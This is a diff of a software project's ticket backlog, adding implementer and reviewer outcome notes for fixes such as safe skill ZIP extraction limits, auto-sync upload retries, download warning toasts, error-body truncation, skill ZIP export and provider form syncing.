+- Implementer: In archive.rs, restore_skills_zip now resolves a symlinked SSOT to its target (resolve_ssot_root; a dangling link gives the localized error webdav.sync.skills_ssot_dangling_link) and swaps it through a hidden `.<name>.sync-bak-<pid>-<nanos>` sibling that never reuses an existing path, inside the new replace_ssot_root. It no longer deletes skills.bak, and rollback failures are logged instead of ignored. backup_current_skills stores the resolved target, so a DB-import rollback refills the target and leaves the link alone. Added 6 tests, including a socket-based copy failure that exercises the rollback path and runs as root.
+- Reviewer: The functional change is correct and every acceptance criterion holds. resolve_ssot_root canonicalizes a symlinked SSOT and returns a localized error for a dangling link. replace_ssot_root first renames the root to a unique hidden `.<name>.sync-bak-<pid>-<nanos>` sibling, which never reuses an existing path, so a failed rename (mount point, EXDEV) leaves nothing changed. A failure after that point moves the backup back, and rollback errors are logged. skills.bak is never touched. backup_current_skills stores the resolved target, so the DB-failure rollback refills the target and keeps the link. The non-symlink behaviour is the same as before. One defect, in a test: replace_ssot_root_failure_restores_previous_root_without_backup bound a Unix socket at <tmpdir>/.tmpXXXX/extracted/skill-b/socket. Under the per-worktree TMPDIR used here that path is 108 bytes, which exceeds sun_path, so the test panicked with 'path must be shorter than SUN_LEN'. It passed for the implementer only because their worktree path was one character shorter. Fixed by using one-letter names (x/b/s).
+
 #### SYN2-01
 
 **Harden skill repo/ZIP extraction: zip-slip, size and entry caps, symlink cycles, off-runtime extraction**
 
 - Type: security · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket SYN-01
-- Batch: C22 (L6_app_syn) · Status: planned
+- Batch: C22 (L6_app_syn) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/skill.rs`, `src/lib/errors/skillErrorParser.ts`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/lib/skillErrorParser.test.ts`
 
 **Problem.** SkillService::download_and_extract (src-tauri/src/services/skill.rs:2340-2413) buffers the whole GitHub archive with `let bytes = response.bytes().await?;` (2357, no size cap), then joins the raw entry name: `let file_path = file.name().to_string();` (2378), `strip_prefix(&format!("{root_name}/"))` (2381) and `let outpath = dest.join(relative_path);` (2391) instead of `enclosed_name()`. The URL is always a github.com archive (download_repo, 2319-2322) and git trees cannot contain `..` names, so the zip-slip part is defense-in-depth rather than an exploitable bug today; the practical problems are: (a) unbounded memory for large repositories, (b) `std::io::copy(&mut file, &mut outfile)?;` (2405) and the local-ZIP path extract_local_zip (2769-2817, uncapped copy at 2809, no entry-count limit) accept zip bombs from user-supplied third-party .zip/.skill files, (c) symlink loops: resolve_symlinks_in_dir (2577-2621) only checks `resolved.starts_with(&canonical_base)` (2602) and then `Self::copy_dir_recursive(&resolved, link_path)?` (2613); copy_dir_recursive (2416-2431) follows `path.is_dir()` (2424), so a repo entry `sub/loop -> ..` (git and GitHub archives preserve symlinks) re-copies the whole tree into itself level by level until ENAMETOOLONG (~400+ levels on Linux), writing hundreds of copies of the repo content before the install fails, and (d) the extraction runs synchronously inside the async install/update/check-updates futures (commands/skill.rs install_skill_unified ~95-107, update_skill, check_skill_updates are not wrapped in spawn_blocking), blocking a tokio worker. The sync path already has such guards (MAX_EXTRACT_ENTRIES at services/webdav_sync/archive.rs:18, copy_entry_with_total_limit at archive.rs:468, mark_visited_dir at 463).
@@ -1607,12 +1998,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise with compatible corrections. Problem framing from the evidence lens (zip-slip is defense-in-depth because downloads are always github.com archives; the real issues are unbounded buffering, zip bombs via local ZIP, the ancestor-symlink copy loop and blocking extraction). Proposal/tests from the design lens: every remaining component must be Component::Normal (both found the enclosed_name interior-`..` hole), materialized symlink copies count toward the byte budget via a new copy_dir_capped, and the TempDir moves into the spawn_blocking task so a 60 s timeout cannot delete it under a running extraction (preferred over the evidence lens's 'download_repo keeps owning it'). Overlaps: SYN2-04 (adjacent skillErrorParser mapping + locale keys), SYN2-13 (calls download_repo, which this ticket changes).
 
+**Implementation outcome.** done (review added fixes) — batch C22; commits 0e7aa86; review fixes 1c727f6.
+
+- Implementer: Done per spec: collect_capped (256 MB download cap), a shared extract_zip_safely (only Normal path components; `.` is ignored so old local zips still work; 50k entries; 1 GiB unpacked via take()), skipping links to their own ancestor, copy_dir_capped/copy_file_capped, spawn_blocking extraction that owns the TempDir, and the ARCHIVE_TOO_LARGE {limitMb} / ARCHIVE_TOO_MANY_ENTRIES {limit} errors mapped and translated in en/zh/zh-TW/ja. Two small additions beyond the spec: materialized symlink copies also count toward the entry limit (empty-file copies are not caught by a byte cap), and symlink targets longer than 4096 bytes are skipped; 13 new unit tests plus 3 new vitest cases.
+- Reviewer: Everything in the spec is implemented and tested: collect_capped (256 MB download cap), the shared extract_zip_safely (only Normal path components, 50k entries, 1 GiB unpacked, take()-bounded copy), skipping links to their own ancestor, copy_dir_capped/copy_file_capped counted against the same budget, and spawn_blocking extraction that owns the TempDir. The ARCHIVE_TOO_LARGE / ARCHIVE_TOO_MANY_ENTRIES errors are mapped and translated in all 4 locales. I checked zip-slip handling against zip 2.4.2's enclosed_name, and that symlinks are never written to disk and materialization always terminates.  Defect found and fixed: download_repo moved on to the main/master fallback after any error, including the new limit errors. An oversized repo was downloaded a second time, and the fallback branch's 404 replaced ARCHIVE_TOO_LARGE, so the user saw 'download failed 404 / check repo URL' and the new localized messages almost never appeared for repo installs. Limit errors are now returned at once, detected by the new is_archive_limit_error helper, with a unit test.
+
 #### SYN2-12
 
 **Auto-sync: retry transient upload failures with backoff instead of dropping the change**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C24 (L6_app_syn) · Status: planned
+- Batch: C24 (L6_app_syn) · Status: done (review approved)
 - Files: `src-tauri/src/services/auto_sync.rs`, `src-tauri/src/services/webdav_auto_sync.rs`, `src-tauri/src/services/s3_auto_sync.rs`, `src-tauri/src/services/webdav.rs`, `src-tauri/src/services/s3.rs`
 
 **Problem.** run_worker_loop (src-tauri/src/services/auto_sync.rs:228-256) debounces change signals and then does `if let Err(err) = flush().await { log::warn!("[{tag}][AutoSync] Upload failed: {err}"); }` (251-253): a single failed auto upload (Wi-Fi drop, WebDAV 503, S3 throttling 429) is never retried, so local changes stay unsynced until the user changes something else, and every failure emits an `error` status that the frontend shows as an error toast (src/App.tsx sync status listener ~465-517). Transport errors carry distinguishable localized keys (webdav.connection_failed/put_failed/get_failed/head_failed at webdav.rs:147/242/267/312, s3.connection_failed/put_failed/get_failed/head_failed at s3.rs:353/397/440/506), but HTTP status errors all use one key (`webdav.http.status`, webdav.rs:400; `s3.http.status`, s3.rs:286), so 5xx/429 cannot be told apart from 401/403.
@@ -1632,12 +2028,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accepted; design lens revised with additions that do not conflict: include webdav.mkcol_failed in the transient set (verified the key exists in webdav.rs), define exactly how finish_auto_upload chooses 'retrying' vs 'error' (non-final transient failures do not overwrite last_error), restructure the outer loop so a signal during backoff starts a fresh debounce, and use real millisecond backoffs (tokio test-util is not enabled). App.tsx ignores statuses other than conflict/error, so 'retrying' needs no frontend change. Absorbs backlog SYN-20. Overlaps SYN2-10 (run_auto_sync_upload signature).
 
+**Implementation outcome.** done (review approved) — batch C24; commits f7779fe.
+
+- Implementer: Transient auto-upload failures are now retried after 30 s, 120 s and 600 s, as specified. Retryable failures are detected by `is_transient_sync_error` over an error-key allowlist that includes `webdav.mkcol_failed`; WebDAV/S3 5xx/408/429 errors now use `*.http.status_transient`. A new change signal during a wait cancels the retry and starts a fresh debounce. Non-final transient failures emit `retrying` without saving last_error. The worker tests use real millisecond backoffs, plus the 1 s debounce.
+- Reviewer: No defects found. Checked the following. The transient key set matches the spec, including webdav.mkcol_failed. 5xx, 408 and 429 map to *.http.status_transient in both webdav_status_error and s3_status_error; 401, 403, 404 and 409 keep *.http.status, and no code matches on these keys. run_worker_loop retries only non-final transient errors. A signal during a backoff wait (or one already queued) becomes pending_signal and starts a fresh debounce; a closed channel returns. The sync lock is held only inside each flush, never across a wait. finish_auto_upload emits 'retrying' without persisting last_error only when the attempt is non-final and the error is transient; every other case keeps the old persist+emit path. App.tsx ignores statuses other than conflict and error, so 'retrying' raises no toast. Both bindings re-read settings on each attempt, so a disabled auto-sync stops retries. The tests cover every test-plan case with real ms backoffs and are not tautological; new_signal_cancels_backoff asserts the second call waits at least the 1 s debounce. Nits, not fixed: the retryable-status predicate is duplicated in webdav.rs and s3.rs. Under a continuous stream of changes during an outage, each burst restarts at attempt 0, so the final error may surface late (this follows the spec's design).
+
 #### SYN2-R1
 
 **Show the post-download sync warning instead of a plain success toast after WebDAV/S3 downloads**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: accept)
-- Batch: C24 (L6_app_syn) · Status: planned
+- Batch: C24 (L6_app_syn) · Status: done (review approved)
 - Files: `src/lib/syncResult.ts (new)`, `src/lib/api/settings.ts`, `src/components/settings/WebdavSyncSection.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/lib/syncResult.test.ts (new)`, `tests/components/WebdavSyncSection.test.tsx`
 
 **Problem.** After a manual download the backend re-projects the restored data into the live app configs and, when that fails, still returns success with a `warning` field: commands/webdav_sync.rs:154-177 (`post_sync_warning_from_result(spawn_blocking(run_post_import_sync))` then `attach_warning(result, warning)`) and commands/s3_sync.rs:118-137; the warning text is the localized `sync.post_operation_sync_failed` (commands/sync_support.rs:19-36). The UI drops it: handleDownloadConfirm (src/components/settings/WebdavSyncSection.tsx:630-650) does `await settingsApi.webdavSyncDownload(); toast.success(t('settings.webdavSync.downloadSuccess'))`, handleS3DownloadConfirm (838-860) is identical, and `WebDavSyncResult` (src/lib/api/settings.ts:29-31) only declares `status`. So when the restored provider could not be written to e.g. ~/.claude/settings.json (permissions, invalid live file, takeover state) the user is told the restore succeeded while the CLI keeps using the old config. The SQL-import path already handles the equivalent case with a warning toast (src/hooks/useImportExport.ts:104-125, settings.importPartialSuccess). attach_warning lives in commands/sync_support.rs:38-46; no frontend code reads `.warning` from sync results (grep).
@@ -1656,12 +2057,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses independently created this ticket (same id SYN2-R1) while splitting SYN2-11: the download commands attach `warning` when run_post_import_sync fails (commands/webdav_sync.rs:166-175, commands/s3_sync.rs:127-136) but WebDavSyncResult declares only status (settings.ts:29-31) and both handlers always toast.success (WebdavSyncSection.tsx:638-639, 849-850). Merged: design lens's pure helper describeDownloadResult in src/lib/syncResult.ts (SYN2-11 extends it) plus the evidence lens's S3 component test case. Frontend-only, cheap, fully unit-testable. Base for SYN2-11.
 
+**Implementation outcome.** done (review approved) — batch C24; commits 21773de.
+
+- Implementer: `WebDavSyncResult` gains optional `warning`, `sourceLayout` and `sourcePath`. The new `src/lib/syncResult.ts` `describeDownloadResult` makes both download handlers show `toast.warning(..., {closeButton:true})` with the `downloadPartialSuccess` key (added in en/zh/zh-TW/ja) when a warning is present, and the unchanged success toast otherwise. Tests added in tests/lib/syncResult.test.ts, plus WebDAV and S3 warning/success cases in WebdavSyncSection.test.tsx.
+- Reviewer: No defects found. describeDownloadResult returns a warning for a non-empty (trimmed) warning string and success otherwise. Both handlers use toast.warning(msg,{closeButton:true}) and keep invalidateQueries; the error path is unchanged. i18n has escapeValue:false, so file paths in the warning are not HTML-escaped. All four locales have real translations, and the locale parity test passes. Component tests cover WebDAV with a warning, and S3 with and without one. The test file was already not prettier-formatted at base, and format:check covers only src/, so leaving it unformatted is acceptable.
+
 #### SYN2-05
 
 **Fix 'import skills from apps': validate directory names, copy atomically, link into newly enabled apps, preselect OpenClaw**
 
 - Type: fix · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C22 (L6_app_syn) · Status: planned
+- Batch: C22 (L6_app_syn) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/skill.rs`, `src/components/skills/UnifiedSkillsPanel.tsx`, `src-tauri/tests/skill_sync.rs`
 
 **Problem.** SkillService::import_from_apps (src-tauri/src/services/skill.rs:1463-1567) joins the frontend-supplied directory unchecked: `let skill_path = base.join(&dir_name);` (1496) and `let dest = ssot_dir.join(&dir_name);` (1520), although install paths validate names with sanitize_install_name (2194). The copy is not atomic: `if !dest.exists() { Self::copy_dir_recursive(&source, &dest)?; }` (1521-1523) leaves a half-copied SSOT dir on failure, and the next attempt skips the copy because dest exists and records a partial skill with its hash. The chosen apps are saved (`let apps = selection.apps;` 1529, `db.save_skill(&skill)?;` 1556) but nothing is linked into apps the user newly enabled, so e.g. a skill imported from Claude with Codex ticked is missing in Codex until some later sync. On the frontend the ImportSkillsDialog (src/components/skills/UnifiedSkillsPanel.tsx ~755-768) preselects each app from `skill.foundIn` except `openclaw: false` (hard-coded, also in the fallback at ~792), although scan_unmanaged labels OpenClaw sources as 'openclaw' (AppType::all). Importing a skill found in ~/.openclaw/skills therefore saves it disabled for OpenClaw, and the next sync_to_app(OpenClaw) (services/skill.rs:1849-1916, `Some(skill) => !skill.apps.is_enabled_for(app)` -> remove_path) deletes the user's original OpenClaw skill directory. The directory names normally come from scan_unmanaged's read_dir entries, so the traversal check is defense-in-depth; toggle_app (1373-1395) links the skill into the app, import does not, and useImportSkillsFromApps (src/hooks/useSkills.ts:209-224) only updates caches. SKILLS_APP_IDS (src/config/appConfig.tsx:29-37) deliberately hides OpenClaw from the skill toggles, but the backend still treats ~/.openclaw/skills as a managed target (get_app_skills_dir 548, scan_unmanaged, sync_to_app run for all apps from sync_current_to_live, provider/live.rs:1295-1299).
@@ -1683,13 +2089,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Lenses agree on the backend part (name validation, install_dir_atomically, link into newly enabled apps without touching existing entries) and disagree on the OpenClaw preselect: the evidence lens removed it (UI hides OpenClaw, so the user cannot untick it) and opened SYN2-R2; the design lens kept it. Decided by reading the code: the dialog hard-codes `openclaw: false` (UnifiedSkillsPanel.tsx:765/792), scan_unmanaged labels ~/.openclaw/skills sources 'openclaw', and sync_to_app(OpenClaw) runs after every config import / cloud download and removes a managed-but-disabled entry via remove_path (1882-1897) - so importing a skill found only in OpenClaw deletes the user's OpenClaw folder. SYN2-R2 does not prevent this (identical copy counts as owned), so the minimal preselect is kept; it preserves existing state rather than exposing a hidden toggle. Overlap with SYN2-R2 is semantic (same ownership rules), different functions.
 
+**Implementation outcome.** done (review added fixes) — batch C22; commits 56eaf2d; review fixes 28a5f03.
+
+- Implementer: Backend done as specified: import names are checked with sanitize_install_name (must equal the input), the SSOT copy goes through install_dir_atomically, and the skill is linked into enabled apps that have no entry yet (failures only warn). Deviation: I did not make the OpenClaw preselect change in UnifiedSkillsPanel.tsx because the Rust SkillApps has no openclaw field (is_enabled_for(OpenClaw) is always false), so the backend silently drops apps.openclaw. Instead, real directories in apps that cannot enable skills (OpenClaw) are never treated as owned, so sync_to_app(OpenClaw) and uninstall keep the imported OpenClaw original. Tests: traversal/invalid names, linking into newly enabled apps, OpenClaw original survives sync and uninstall.
+- Reviewer: The backend part meets the spec. Names are checked with sanitize_install_name and must equal the input. The SSOT copy goes through install_dir_atomically. The skill is linked into enabled apps that have no entry yet, and existing entries are never touched.  The implementer did not make the OpenClaw preselect change in the frontend, and that is justified. The Rust SkillApps has no openclaw field (is_enabled_for(OpenClaw) is always false), so the backend would drop apps.openclaw=true. The goal behind that criterion, keeping the user's OpenClaw original, is met in the backend instead: real directories in apps that cannot enable skills are never treated as owned. The test imported_openclaw_original_survives_sync_and_uninstall covers this. Acceptance criterion 5 (the frontend preselect) is therefore replaced, not implemented literally.  Test weakness fixed: in import_from_apps_rejects_traversal_directory, the `skills/padded` and ` padded ` selections pointed at folders that do not exist, so they would pass even without validation. They now target real `nested/inner` and ` padded` skill folders that the old code would have imported.
+
 #### SYN2-15
 
 **Share a usage HTTP helper: truncate error bodies and make balance parsers unit-testable**
 
 - Type: refactor · Priority: P3 · Effort: M · Review value 2/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket SYN-13
-- Batch: C24 (L6_app_syn) · Status: planned
+- Batch: C24 (L6_app_syn) · Status: done (review approved)
 - Files: `src-tauri/src/services/usage_http.rs (new)`, `src-tauri/src/services/mod.rs`, `src-tauri/src/services/balance.rs`, `src-tauri/src/services/coding_plan.rs`, `src-tauri/src/services/model_fetch.rs`, `src-tauri/src/services/codex_oauth_models.rs`
 
 **Problem.** Each balance query embeds the raw upstream response body in the user-facing error: `let body = resp.text().await.unwrap_or_default(); return Ok(make_error(format!("API error (HTTP {status}): {body}")));` in query_deepseek (src-tauri/src/services/balance.rs:95-96), query_stepfun (173), query_siliconflow (238), query_openrouter (308), query_novita (374), and the same pattern six times in coding_plan.rs (133-134, 352-353, 448-449, 526-527, 1247-1248 and the Volcengine path `let raw = resp.text().await.unwrap_or_default(); ... VolcCall::Soft(format!("API error (HTTP {status}): {raw}"))` at 939-950). A Cloudflare/HTML error page therefore lands verbatim (tens of KB) in the usage badge/tooltip. model_fetch.rs already truncates with its own truncate_body (202, 512 chars, '…') and codex_oauth_models.rs another variant (119, '...'). balance.rs has no tests at all: response parsing is inlined in the async query fns and only reachable over the network. (There is no BalanceInfo type: the query fns build UsageResult via make_error / UsageData, balance.rs:45.)
@@ -1708,12 +2119,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise identically: the 11th raw-body site in the Volcengine helper (coding_plan.rs:939-950, keep its structured `(HTTP {status}, {code})` branch). Design lens's corrections kept: parsers return UsageResult (no BalanceInfo type), the body reader caps at 64 KiB via Response::chunk(). isTransientUsageError (src/lib/query/queries.ts:138-163) only parses the unchanged 'HTTP <code>' prefix, so truncation is safe. Cross-area overlap with APP2-15 (balance.rs UsageResult literals) - merge sequentially.
 
+**Implementation outcome.** done (review approved) — batch C24; commits 492ac07.
+
+- Implementer: New `services/usage_http.rs` provides `truncate_error_body`, `read_body_capped` (64 KiB) and `read_error_body` (512 chars, ending in '…'). They replace all 10 balance/coding_plan sites and the Volcengine raw fallback, whose JSON code/msg branch still parses the capped raw body. Message prefixes are unchanged. model_fetch and codex_oauth_models now call `read_error_body` instead of their own `truncate_body`, which was removed; the Codex suffix is now '…'. The five balance parsers are pure `parse_*_balance` fns, with unit tests and a loopback test for a 100 KiB body.
+- Reviewer: No defects found. All 11 raw-body sites now use read_error_body, or read_body_capped plus truncate_error_body: 5 in balance, 5 in coding_plan, and the Volcengine fallback. The Volcengine JSON code/msg branch is kept, and every message prefix is byte-identical. model_fetch and codex_oauth_models use the shared helper; Codex's suffix is now '…', and whitespace in those excerpts is now collapsed, which is intended. truncate_error_body cuts on char boundaries, and text of exactly max_chars is not cut. The 64 KiB reader stops on a read error and copes with a server write failing after the client stops reading. The five parse_*_balance functions keep the old logic. Their tests cover string and number fields, missing fields and unavailable states, and a loopback test sends a 100 KiB body.
+
 #### SYN2-14
 
 **Export installed skills as a ZIP that can be re-imported with 'Install from ZIP'**
 
 - Type: feature · Priority: P3 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C23 (L6_app_syn) · Status: planned
+- Batch: C23 (L6_app_syn) · Status: done (review approved)
 - Files: `src-tauri/src/services/skill.rs`, `src-tauri/src/services/webdav_sync/archive.rs`, `src-tauri/src/commands/skill.rs`, `src-tauri/src/lib.rs`, `src/lib/api/skills.ts`, `src/components/skills/UnifiedSkillsPanel.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/UnifiedSkillsPanel.test.tsx`
 
 **Problem.** Users can install skills from a ZIP (SkillService::install_from_zip, src-tauri/src/services/skill.rs:2633; open_zip_file_dialog in commands/import_export.rs:161) but cannot export them: grep finds no export_skill/exportSkill anywhere in src or src-tauri/src. Sharing a locally written skill with a teammate or moving a subset to another machine without WebDAV/S3 requires zipping ~/.cc-switch/skills by hand. The building blocks exist: zip_dir_recursive (services/webdav_sync/archive.rs:312-393) already zips a skills tree safely (skips dot names, keeps symlink content within the root, cycle guard), and save_text_export (commands/import_export.rs:115-140) shows the dialog + spawn_blocking pattern.
@@ -1735,6 +2151,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise; both found skill rows have icon buttons, not a menu. They disagree on where 'Export all' goes (evidence: App.tsx header via a new imperative-handle method; design: the panel's own toolbar next to 'Check updates'). Checked UnifiedSkillsPanel.tsx:362-412: the toolbar exists and hosts Update all / Check updates, so the design placement is coherent and keeps App.tsx (touched by many tickets) out of the file list. Design lens's other corrections kept: zip each skill rooted at its canonical dir (an SSOT entry can be a symlink outside the SSOT in Unified mode), dialog outside SKILL_FS_LOCK, zip under it, temp sibling + rename, structured errors, keys skills.export.{button,all,success,failed}. Overlaps generate_handler!/commands/skill.rs with SYN2-08/13 (additive).
 
+**Implementation outcome.** done (review approved) — batch C23; commits ec41f5c.
+
+- Implementer: Backend pieces: archive.rs zip_dirs_to_file (writes to a temp sibling, then renames; one folder per canonical skill dir), SkillService::export_to_zip (structured INVALID_SKILL_DIRECTORY / SKILL_NOT_FOUND / SKILL_DIR_NOT_FOUND errors, case-insensitive dedupe), and the export_skills_zip command, which opens the save dialog outside SKILL_FS_LOCK and zips under it. Frontend: skillsApi.exportZip, a per-row FolderArchive icon button, an 'Export all' toolbar button, and skills.export.{button,all,success,failed} in all 4 locales. The empty-selection error is a plain (non-structured) message, because the UI never sends an empty list.
+- Reviewer: No defects found. zip_dirs_to_file writes a hidden temp sibling (create_new), syncs it, renames it into place, and removes the temp on any error. Each skill is zipped rooted at its canonical directory, with hidden names skipped and inner symlinks stored as content. export_to_zip validates names with sanitize_install_name, matches installed skills case-insensitively (the same convention skill.rs uses elsewhere), dedupes, requires SKILL.md, and returns structured INVALID_SKILL_DIRECTORY / SKILL_NOT_FOUND / SKILL_DIR_NOT_FOUND errors whose context keys match the existing frontend translations. The command opens the save dialog outside SKILL_FS_LOCK and zips under it; a cancelled dialog returns Ok(None). It is registered in lib.rs and has a live wrapper (skillsApi.exportZip), and the commandContract test passes. The UI has a per-row FolderArchive button with title and aria-label before uninstall, plus an 'Export all' toolbar button that is disabled when there are no skills or an export is running. Real translations are present in all 4 locales, and escapeValue is false, so the path interpolates cleanly. Tests cover the export/install round trip, unknown and traversal names, leftover temp files after failures, linked skill dirs, and the vitest cases for export all, row export, cancel with no toast, and the error toast. Minor notes, not changed: the empty-selection error is plain Chinese text (the UI never sends an empty list), and validation runs after the dialog, as the spec places it.
+
 ### FEP — Frontend: provider management
 
 #### FEP2-01
@@ -1742,7 +2163,7 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Re-sync OpenCode/OpenClaw/Hermes form fields from JSON-editor edits and make the OpenClaw User-Agent toggle touch only the User-Agent header**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C25 (L7_fep) · Status: planned
+- Batch: C25 (L7_fep) · Status: done (review approved)
 - Files: `src/components/providers/forms/hooks/useOpencodeFormState.ts`, `src/components/providers/forms/hooks/useOpenclawFormState.ts`, `src/components/providers/forms/hooks/useHermesFormState.ts`, `src/components/providers/forms/ProviderForm.tsx (3 hook call sites ~835-875: pass settingsConfig: watchedSettingsConfig; overlaps FEP2-02/06/08/09/13 in other regions)`, `tests/hooks/useOpencodeFormState.test.tsx`, `tests/hooks/useOpenclawFormState.test.tsx (new)`, `tests/hooks/useHermesFormState.test.tsx (new)`
 
 **Problem.** The three additive-app form hooks copy initialData into local field state once (useState initializers: useOpenclawFormState.ts:75-103 `parseOpenclawField(initialData, 'baseUrl', '')`, useOpencodeFormState.ts:59-98, useHermesFormState.ts:94-124) and never re-read settingsConfig afterwards. For these apps ProviderForm renders the field widgets AND a JsonEditor bound to the same settingsConfig (ProviderForm.tsx:2344 opencode, :2369 openclaw/hermes, `onChange={(config) => form.setValue('settingsConfig', config)}`), so after a JSON edit the widgets show stale values. The field handlers then write whole collections back from that stale state: useOpenclawFormState.ts:150-156 and useHermesFormState.ts:169-180 `config.models = models`, useOpencodeFormState.ts:169-177 `config.models = models`, :145-167 `config.options.headers = nextHeaders` and :179-204 (deletes every unknown option, re-adds from local state). Concretely: add a model in the JSON editor, then rename any row in the Models editor -> the JSON-added model is deleted from settingsConfig and lost on save. Separately the OpenClaw User-Agent switch (useOpenclawFormState.ts:160-172) does `config.headers = { 'User-Agent': OPENCLAW_DEFAULT_USER_AGENT }` when enabled and `delete config.headers` when disabled, wiping every other header (custom auth/X- headers, or a preset's own UA such as openclawProviderPresets.ts:2421-2424). Claude/Codex fields already re-sync from JSON since phase-1 FEP-04 (useWatch + useBaseUrlState/useApiKeyState sync effects); the additive apps never got it.
@@ -1767,12 +2188,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses verified the stale field state (initializer-only), whole-collection writes and the UA toggle wiping headers. Took the design lens's version: optional settingsConfig param (keeps the existing opencode harness valid), appId-gated sync effect, OpenCode draft-row preservation, case-insensitive UA helper (also the evidence lens's step 6), QueryClientProvider for the new hook tests. Shares useOpenclawFormState/useHermesFormState with FEP2-06 (one-line change there).
 
+**Implementation outcome.** done (review approved) — batch C25; commits 3d543bd.
+
+- Implementer: The three additive hooks take an optional settingsConfig, which ProviderForm sets to watchedSettingsConfig. A shared hooks/useSettingsConfigSync.ts handles the sync: it skips the hook's own writes, also clears the last-written marker so an undo back to the same string still re-syncs, ignores JSON that does not parse or is not an object, and is gated on appId. reset/sync share applyConfigToState with type guards, OpenCode draft rows are kept, and the OpenClaw UA toggle touches only the User-Agent header, matched case-insensitively by an exported findUserAgentKey. Tests: the opencode hook test now uses a rerender harness; new useOpenclawFormState/useHermesFormState tests (QueryClientProvider, UA table) and a form-level ProviderForm.additiveSync.test.tsx.
+- Reviewer: None blocking. useSettingsConfigSync gates on appId and skips the hook's own writes by comparing against the last written string; the marker is cleared on every run, so a no-op write or an undo is handled. It ignores JSON that does not parse or is not an object. applyConfigToState has type guards and never touches the provider key. OpenCode keeps draft-prefixed header and option rows. The OpenClaw User-Agent toggle only adds or removes the User-Agent entry (matched case-insensitively), keeps an existing value, and removes headers only when it becomes empty. I checked the field components for local state that a re-sync could clobber: model rows use ref-stable keys and none was found. The OMO opencode path parses config exactly as before, and the parsed state is unused there. The tests cover every acceptance criterion: hook rerender harness, model kept after a rename, draft rows kept, no re-parse of own writes, invalid input, other-app gating and the UA table, plus form-level tests.
+
 #### FEP2-14
 
 **Let provider search match configured model IDs and show the number of matches**
 
 - Type: feature · Priority: P3 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C26 (L7_fep) · Status: planned
+- Batch: C26 (L7_fep) · Status: done (review added fixes)
 - Files: `src/components/providers/ProviderList.tsx (getSearchableEndpoints 58-77, filteredProviders 313-327, search hint ~551; overlaps FTR2-01/FTR2-11 in other regions)`, `src/utils/providerSearch.ts (new)`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/utils/providerSearch.test.ts (new)`, `tests/components/ProviderList.test.tsx`
 
 **Problem.** The Ctrl+F provider search (ProviderList.tsx:313-327) matches only name, notes, websiteUrl and getSearchableEndpoints (58-77). With many relay providers users typically look for 'which provider serves model X' (e.g. 'glm-4.6'), but model IDs are not searchable: Claude/Claude Desktop env ANTHROPIC_MODEL / ANTHROPIC_DEFAULT_{HAIKU,SONNET,OPUS}_MODEL, Codex top-level TOML `model` (extractCodexModelName, src/utils/providerConfigUtils.ts:1412), Gemini env GEMINI_MODEL, OpenCode `models` keys and `.name`, OpenClaw `models[].id/name`, Hermes `models[].id/name`. The panel also gives no count of matches; the scope hint (provider.searchScopeHint, ~551) says only 'Matches provider name, notes, and URL.'
@@ -1794,13 +2220,18 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses verified that search matches only name/notes/website/endpoints and that no model search or count exists. Used the design lens's memoized search index, grokbuild exclusion (default-model fallback would give false matches) and drag-disable regression criterion, plus the evidence lens's note about reusing FEP2-05's endpoint extractor. Sole owner of ProviderList.getSearchableEndpoints.
 
+**Implementation outcome.** done (review added fixes) — batch C26; commits 7c05806; review fixes 5254202.
+
+- Implementer: New src/utils/providerSearch.ts holds getSearchableEndpoints (moved unchanged), getSearchableModels and buildProviderSearchText. ProviderList now filters against a memoized per-provider index and shows '<n> of <total>' only while a keyword is entered. Models searched: Claude ANTHROPIC_MODEL, SMALL_FAST and DEFAULT_{HAIKU,SONNET,OPUS,FABLE}; the Codex TOML model; GEMINI_MODEL; the OpenCode/OpenClaw/Hermes catalogs (array or dict form). Small addition beyond the spec: Claude Desktop also searches its route upstream models (meta.claudeDesktopModelRoutes). grokbuild is excluded; the placeholder/scope-hint strings changed and provider.searchResultCount was added in all 4 locales.
